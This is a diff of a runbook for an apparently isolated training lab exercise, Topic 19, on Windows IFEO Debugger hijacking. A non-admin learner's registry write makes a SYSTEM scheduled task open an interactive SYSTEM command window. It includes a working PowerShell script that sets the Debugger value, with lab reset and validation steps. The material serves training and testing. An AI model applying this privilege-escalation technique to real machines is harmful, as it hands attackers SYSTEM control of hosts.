@@ -50,141 +50,127 @@ The fixture registers a SYSTEM task that launches a protected dedicated
 executable every minute. Initially the dedicated IFEO Debugger value is
 *absent*. A candidate vulnerability is not yet a proven exploit.
 
-## Current qualification: bounded SYSTEM execution, not interactive access
+## Current candidate: isolated local interactive SYSTEM CMD
 
-The operator's 2026-12-05 screenshots demonstrate the real learner RDP
-`NORTH\\rickon.stark` token at Medium integrity (`S-1-16-8192`),
-explicit BUILTIN\\Users `SetValue, ReadKey` on the dedicated 64-bit IFEO key,
-a successful `Debugger` value write from that non-admin RDP session, and
-`NORTH_TOPIC19_IFEO_SYSTEM_PROOF=PASS` from Kali. This proves a fixed
-SYSTEM `whoami /all` callback into a protected report, **not an
-interactive command session or reverse shell**.
+**Source implemented, Windows runtime NOT YET QUALIFIED.** The previous
+file-based proof from 2026-12-05 established that Rickon's genuine non-admin,
+Medium-integrity RDP token can modify the dedicated 64-bit IFEO Debugger
+value and cause a SYSTEM launch. The fixed `whoami /all` file was **not**
+an interactive shell and is now superseded as the intended learner outcome.
 
-The historical `--exercise` runner is **disabled and fails closed**
-(`NORTH_TOPIC19_INTERACTIVE_GATE=BLOCKED`, exit 3). It used Ansible Windows
-`runas`, which was independently observed to create a High-integrity
-(`S-1-16-12288`) token instead of Rickon's normal RDP Medium-integrity
-token, and it automatically reset/reapplied after the file proof.
-Neither that execution path nor its `PASS` marker meets learner acceptance.
-Do not bypass the token gate or reuse the historical runner.
+The current candidate uses the same NORTH `CreateProcessAsUser`/RDP-session
+console-launch pattern as previously validated topics 14/15/18, compiled
+as the dedicated `KingdomIfeoProof.exe`. The source has no network
+listener, reverse TCP connection, or command relay. It accepts only the
+dedicated IFEO target, checks local machine WS01 and SYSTEM token, locates
+Rickon's active NORTH RDP session, avoids duplicate named CMD windows,
+and requests a new SYSTEM CMD in `winsta0\\default` with title
+`NORTH_TOPIC19_IFEO_SYSTEM_CMD`.
 
-The retained `--validate` and `--verify-exploit` commands check only
-the existing bounded fixture; `--verify-exploit` is a historical
-**noninteractive identity regression**, not the interactive release gate.
+A SYSTEM scheduled task normally executes in Session 0. The bounded
+launcher explicitly selects Rickon's RDP session; simply running
+`cmd.exe` under the task without this step would not show the window
+on the learner's desktop. Windows reference:
+https://learn.microsoft.com/en-us/windows/win32/api/processthreadsapi/nf-processthreadsapi-createprocessasuserw
 
-## Interactive acceptance contract — not yet implemented
+The old `--exercise` runner remains **blocked** because Ansible `runas`
+was observed to produce High integrity for Rickon. Do not waive that
+gate or interpret source CI as proof of the new interactive Windows
+behavior.
 
-For a successful learner-facing Topic 19, require all of the following
-as independent, directly observed Windows/Kali runtime evidence:
+## Operator pilot: manual learner interaction and independent validation
 
-1. The source of the IFEO `Debugger` change is Rickon's genuine non-admin,
-   Medium-integrity RDP process. An elevated Ansible `runas` invocation
-   does not qualify as a learner exploit.
-2. The only modified IFEO object is the dedicated `KingdomIfeoTarget.exe`
-   key. Its original ACL, the protected fixture, and the independently
-   scheduled SYSTEM trigger remain isolated from the other 19 topics.
-3. A supervised, ephemeral interactive connection is established to the
-   learner's Kali endpoint on the **isolated NORTH training network**.
-   Bind only to approved lab addresses, reject unrelated peers, and
-   ensure that no listener or callback survives the exercise.
-4. The learner submits more than one command and observes distinct, real
-   outputs within the same connection. Separately verify `whoami`,
-   `hostname`, token SID `S-1-5-18`, and the session termination
-   behavior. A file marker, task status, command echo, or fixed-output
-   transcript cannot substitute for bidirectional interactivity.
-5. The connection ends cleanly on request and failure, without orphan
-   SYSTEM processes, unbounded retry loops, or permanent privileged
-   remote-access services.
-6. Scope-preserving reset, clean validation and reapply succeed, with
-   original per-technique fixtures intact and unchanged UAC, Defender,
-   Windows Firewall, domain secure channel, WinRM and RDP.
-7. Save real operator evidence and Windows build details; repeat the full
-   gate from a clean fixture. Until these are independently witnessed,
-   **Topic 19 remains Candidate and this PR remains draft**.
+Use the existing Kali feature checkout. Because the previous version is
+already installed, first finish preserving the historical screenshots
+and results, and retire only the owned Topic 19 fixture:
 
-Microsoft documents Session 0 isolation for services and SYSTEM
-scheduled tasks. A visible `cmd.exe` window in Rickon's RDP session is
-not the expected consequence of starting a SYSTEM task:
-https://learn.microsoft.com/en-us/windows/win32/services/service-changes-for-windows-vista
-
-The goal is not to weaken UAC, disable security tooling, modify Windows
-system executables, or add permanent administrative access.
-
-## Historical bounded WS01 demonstration (not the interactive release gate)
-
-
-First prove the starting token and inspect the task and Registry key. The PowerShell Registry provider has produced PathNotFound on this WS01 image even when a native Registry64 query finds the key; use the native 64-bit .NET Registry API for authoritative ACL checks:
-
-~~~
-whoami /all
-Get-ScheduledTask -TaskName 'KingdomIfeoHeartbeat' | Select-Object TaskName,State,Principal,Actions
-$k='HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\KingdomIfeoTarget.exe'
-(Get-Acl $k).Access | Format-Table IdentityReference,RegistryRights,AccessControlType
-Get-ItemProperty -Path $k -ErrorAction Stop
-~~~
-
-**Historical bounded regression only:** the learner, not provisioning, supplies the scoped IFEO Debugger value:
-
-~~~
-New-ItemProperty -Path $k -Name Debugger -PropertyType String -Value '"C:\Kingdom LPE\IFEO Hijacking\KingdomIfeoProof.exe"' -Force
-Get-ItemPropertyValue -Path $k -Name Debugger
-~~~
-
-The next scheduled launch of KingdomIfeoTarget.exe should be redirected
-by Windows to KingdomIfeoProof.exe in the SYSTEM task context. The fixed
-proof executable only runs Windows' whoami.exe /all and writes its real
-stdout plus process-token SID to a SYSTEM-owned, non-learner-writable file.
-No task permissions are changed by Rickon. The proof is intentionally
-non-interactive because scheduled SYSTEM tasks execute in Session 0.
-
-After the independent trigger runs, in Rickon's PowerShell:
-
-~~~
-Get-Content 'C:\Kingdom LPE\IFEO Hijacking\KingdomIfeoProof.txt'
-~~~
-
-The report should contain NORTH_TOPIC19_IFEO_EXECUTION=SYSTEM,
-TOKEN_SID=S-1-5-18, WHOAMI_EXIT=0, and a real whoami /all result.
-An existence-only marker is not accepted. The fixed program is not an
-interactive SYSTEM shell; do not claim interactive access.
-
-## Independent Kali proof verification and full rollback
-
-~~~
-bash scripts/check-north-topic19-ifeo.sh --verify-exploit
-bash scripts/check-north-topic19-ifeo.sh --reset
-bash scripts/check-north-topic19-ifeo.sh --clean
-bash scripts/check-north-topic19-ifeo.sh --apply
+~~~bash
+cd "$HOME/kingdoms-topic19-ifeo-pilot"
+git pull --ff-only origin feature/north-topic19-ifeo-pilot-20261205
+bash scripts/check-north-topic19-ifeo.sh --reset &&
+bash scripts/check-north-topic19-ifeo.sh --clean &&
+bash scripts/check-north-topic19-ifeo.sh --apply &&
 bash scripts/check-north-topic19-ifeo.sh --validate
 ~~~
 
-The first step must emit NORTH_TOPIC19_IFEO_SYSTEM_PROOF=PASS;
-reset must emit WINDOWS_LPE_IFEO_HIJACKING=RESET; clean must emit
-WINDOWS_LPE_IFEO_HIJACKING=CLEAN. The final reapply validates a
-fresh vulnerable state and leaves the candidate ready for another learner.
+`--apply` compiles the dedicated launcher from the reviewed source on
+WS01 and creates the one owned SYSTEM heartbeat task, IFEO registry key
+and protected fixture. It does not modify the shared KingdomShell
+source or executable or other Topic fixtures.
 
-Reset is fail-closed: it requires the original ownership manifest and
-binary hashes, the exact task action/principal, an empty or expected
-Debugger value, and no unrelated files/Registry values. It disables
-the task before removing its dedicated key and directory. Unexpected
-artifacts require manual review; the tool never wipes a parent IFEO
-key or touches other scheduled tasks.
+**From Rickon's existing non-elevated RDP PowerShell**, confirm
+`whoami /user` and Medium integrity `S-1-16-8192`.
+Use the native .NET Registry64 API for the sole dedicated value because
+`Get-Acl Registry::...` was observed to report PathNotFound on this
+WS01 image despite the native key existing.
 
-## Required release checklist (interactive)
+~~~powershell
+$ErrorActionPreference = 'Stop'
+if ([Security.Principal.WindowsIdentity]::GetCurrent().Name -ine 'NORTH\rickon.stark' -or
+    -not ((& whoami.exe /groups) -match 'S-1-16-8192')) {
+    throw 'Require Rickon real Medium-integrity RDP session'
+}
+$p = 'SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\KingdomIfeoTarget.exe'
+$proof = 'C:\Kingdom LPE\IFEO Hijacking\KingdomIfeoProof.exe'
+if (-not (Test-Path -LiteralPath $proof -PathType Leaf)) { throw 'Launcher missing' }
+$h = [Microsoft.Win32.RegistryKey]::OpenBaseKey('LocalMachine','Registry64')
+try {
+    $k = $h.OpenSubKey($p,[Microsoft.Win32.RegistryKeyPermissionCheck]::ReadWriteSubTree,
+                       [System.Security.AccessControl.RegistryRights]::SetValue)
+    if (-not $k) { throw 'Scoped IFEO SetValue unavailable' }
+    try {
+        if ($k.GetValueNames() -contains 'Debugger') { throw 'Debugger already configured' }
+        $k.SetValue('Debugger', ('"' + $proof + '"'), [Microsoft.Win32.RegistryValueKind]::String)
+    } finally { $k.Dispose() }
+} finally { $h.Dispose() }
+'NORTH_TOPIC19_RICKON_IFEO_WRITE=PASS'
+~~~
 
-- [x] Actual Medium-integrity Rickon RDP token, scoped Registry ACL, learner
-      value write and bounded SYSTEM identity proof observed (2026-12-05).
-- [ ] Replace the file-only outcome with independently tested bidirectional
-      interactive learner access from the isolated Kali endpoint.
-- [ ] Independently verify SYSTEM SID/identity within that live session.
-- [ ] Verify explicit session termination and no orphan callbacks/processes.
-- [ ] Complete scoped reset, clean validation, reapply and a repeat session.
-- [ ] Validate non-interference with all 19 existing scenarios and NORTH
-      domain trust, UAC, Defender, Firewall, RDP and WinRM.
-- [ ] Collect the operator transcript, guest build and network-scope evidence.
-- [ ] Only after every item passes: update the course lesson, request
-      review, promote the technique and consider a controlled main integration.
+The next scheduled launch should display a **new CMD window** in
+Rickon's RDP desktop with title `NORTH_TOPIC19_IFEO_SYSTEM_CMD`.
+In that new window, interactively type `whoami`, `whoami /priv`,
+`hostname`, and `echo NORTH_TOPIC19_INTERACTIVE_PASS`; capture
+the output and confirm that it remains an open, usable shell.
 
-**Current status: BLOCKED — interactive reverse session has not been
-implemented or demonstrated.** Never translate a successful fixed `whoami`
-proof into a claim of interactive SYSTEM command access.
+With this CMD **still open**, run independently on Kali:
+
+~~~bash
+bash scripts/check-north-topic19-ifeo.sh --verify-exploit
+~~~
+
+The expected marker is
+`NORTH_TOPIC19_IFEO_SYSTEM_CMD_PROCESS=PASS|pid=...|session=...`.
+This validates a named CMD process owned by SID `S-1-5-18` in a
+nonzero interactive session, but **does not alone prove bidirectional
+interaction**. Rickon's typed-command screenshot is required as well.
+
+After collecting both forms of evidence, type `exit` **inside the
+new SYSTEM CMD** (do not close Rickon's regular RDP PowerShell).
+Then run the isolated lifecycle:
+
+~~~bash
+bash scripts/check-north-topic19-ifeo.sh --reset &&
+bash scripts/check-north-topic19-ifeo.sh --clean &&
+bash scripts/check-north-topic19-ifeo.sh --apply &&
+bash scripts/check-north-topic19-ifeo.sh --validate
+~~~
+
+Reset deliberately fails if a matching SYSTEM CMD is still open; it
+does not terminate arbitrary processes or delete unrelated artifacts.
+The final reapply leaves Topic 19 ready for a second learner run.
+
+## Acceptance holds
+
+- [x] Historical Rickon Medium-integrity SetValue and independent bounded SYSTEM file proof observed.
+- [ ] New IFEO interactive source passes tests and syntax checks on the final commit.
+- [ ] New source compiles on actual Windows PowerShell 5.1 and Windows 10 WS01.
+- [ ] Visible interactive SYSTEM CMD appears in **Rickon's** RDP desktop.
+- [ ] Independent process owner SID, session ID and distinct typed commands captured.
+- [ ] Close the shell and pass scoped reset, clean validation and reapply.
+- [ ] Repeat from the clean state and prove other 19 topics and security controls are unaffected.
+- [ ] Promote only after full operator evidence; keep PR draft and Notion unchanged before then.
+
+## Historical bounded proof (superseded)
+
+The 2026-12-05 fixed file proof was successful and remains recorded in this PR. Its `KingdomIfeoProof.txt` artifact is not created by the current interactive candidate. Do not reuse the previous file-based validation as evidence that an interactive CMD exists.
+
